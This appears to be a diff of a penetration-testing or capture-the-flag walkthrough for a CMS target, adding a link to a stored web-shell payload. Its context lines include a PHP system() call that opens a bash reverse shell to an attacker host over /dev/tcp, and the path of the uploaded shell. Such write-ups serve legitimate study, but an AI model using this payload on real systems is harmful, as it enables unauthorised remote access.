@@ -127,6 +127,8 @@ Open `/auth/login`, log in with the new admin password, go to **Assets** and upl
 system('bash -c "bash -i >& /dev/tcp/$LHOST/4444 0>&1"');
 ```
 
+The recorded payload is stored as [php-bash-reverse-shell-cmspit.php](../../../scripts/web-shells/php-bash-reverse-shell-cmspit.php).
+
 The "Direct link" reveals the on-disk path:
 ```
 http://$TARGET/storage/uploads/2026/04/29/69f24f45d48fbshell.php
